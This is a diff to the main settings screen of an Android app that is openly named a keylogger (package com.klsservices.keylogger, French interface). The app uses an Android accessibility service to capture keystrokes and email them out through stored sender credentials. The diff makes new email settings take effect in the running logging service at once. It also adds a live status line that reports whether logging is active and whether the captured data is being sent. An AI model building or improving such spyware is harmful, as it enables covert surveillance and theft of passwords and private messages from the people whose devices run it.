@@ -3,6 +3,8 @@ package com.klsservices.keylogger;
 import android.content.Context;
 import android.content.Intent;
 import android.os.Bundle;
+import android.os.Handler;
+import android.os.Looper;
 import android.provider.Settings;
 import android.text.TextUtils;
 import android.accessibilityservice.AccessibilityServiceInfo;
@@ -20,6 +22,7 @@ public class MainActivity extends AppCompatActivity {
     private EditText etEmailFrom, etEmailTo, etPassword;
     private Button btnSave, btnOpenAccessibility, btnToggleLogging;
     private TextView tvStatus;
+    private final Handler statusHandler = new Handler(Looper.getMainLooper());
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
@@ -47,6 +50,12 @@ public class MainActivity extends AppCompatActivity {
         updateStatus();
     }
 
+    @Override
+    protected void onDestroy() {
+        super.onDestroy();
+        statusHandler.removeCallbacksAndMessages(null);
+    }
+
     private void loadSettings() {
         android.content.SharedPreferences prefs = getSharedPreferences("kl_settings", MODE_PRIVATE);
         etEmailFrom.setText(prefs.getString("email_from", ""));
@@ -71,7 +80,16 @@ public class MainActivity extends AppCompatActivity {
                 .putString("email_password", password)
                 .apply();
 
+        // Propage immediatement au service s'il tourne deja
+        KeyLoggerService svc = KeyLoggerService.getInstance();
+        if (svc != null) {
+            svc.prefs = prefs;
+            KeyLoggerService.emailConfigured.set(true);
+            KeyLoggerService.emailConfigStatus = "oui";
+        }
+
         Toast.makeText(this, "Paramètres sauvegardés ✓", Toast.LENGTH_SHORT).show();
+        updateStatus();
     }
 
     private void openAccessibilitySettings() {
@@ -97,33 +115,49 @@ public class MainActivity extends AppCompatActivity {
     }
 
     private void updateStatus() {
-        android.view.accessibility.AccessibilityManager am = 
+        android.view.accessibility.AccessibilityManager am =
             (android.view.accessibility.AccessibilityManager) getSystemService(Context.ACCESSIBILITY_SERVICE);
         boolean isAccessibilityEnabled = false;
 
-        List<AccessibilityServiceInfo> enabledServices = 
+        List<AccessibilityServiceInfo> enabledServices =
             am.getEnabledAccessibilityServiceList(
                 AccessibilityServiceInfo.FEEDBACK_GENERIC);
 
         for (AccessibilityServiceInfo service : enabledServices) {
-            if (service.getResolveInfo() != null && 
+            if (service.getResolveInfo() != null &&
                 service.getResolveInfo().serviceInfo != null &&
-                service.getResolveInfo().serviceInfo.packageName 
+                service.getResolveInfo().serviceInfo.packageName
                     .equals("com.klsservices.keylogger")) {
                 isAccessibilityEnabled = true;
                 break;
             }
         }
 
+        StringBuilder status = new StringBuilder();
+
         if (!isAccessibilityEnabled) {
-            tvStatus.setText("❌ Keylogger INACTIF - Activez le service d'accessibilité");
+            status.append("❌ Keylogger INACTIF - Activez le service d'accessibilité");
             btnToggleLogging.setText("⏸ Arrêter le KeyLogger");
-        } else if (!KeyLoggerService.loggingEnabled) {
-            tvStatus.setText("⏸ Keylogger EN PAUSE (service actif, logging désactivé)");
-            btnToggleLogging.setText("▶ Reprendre le KeyLogger");
         } else {
-            tvStatus.setText("✅ Keylogger ACTIF");
-            btnToggleLogging.setText("⏸ Arrêter le KeyLogger");
+            if (!KeyLoggerService.loggingEnabled) {
+                status.append("⏸ KeyLogger EN PAUSE (logging désactivé)");
+                btnToggleLogging.setText("▶ Reprendre le KeyLogger");
+            } else {
+                status.append("✅ Keylogger ACTIF");
+                btnToggleLogging.setText("⏸ Arrêter le KeyLogger");
+            }
+
+            // Etat de la config email (cause frequente d'echec silencieux)
+            if (!KeyLoggerService.isEmailConfigured()) {
+                status.append("\n⚠️ EMAILS NON CONFIGURÉS — aucun envoi possible !");
+            } else {
+                status.append("\n📧 Config email OK — ").append(EmailSender.getLastStatus());
+            }
         }
+
+        tvStatus.setText(status.toString());
+
+        // Rafraichissement periodique pour afficher l'etat d'envoi en temps reel
+        statusHandler.postDelayed(this::updateStatus, 2000);
     }
 }
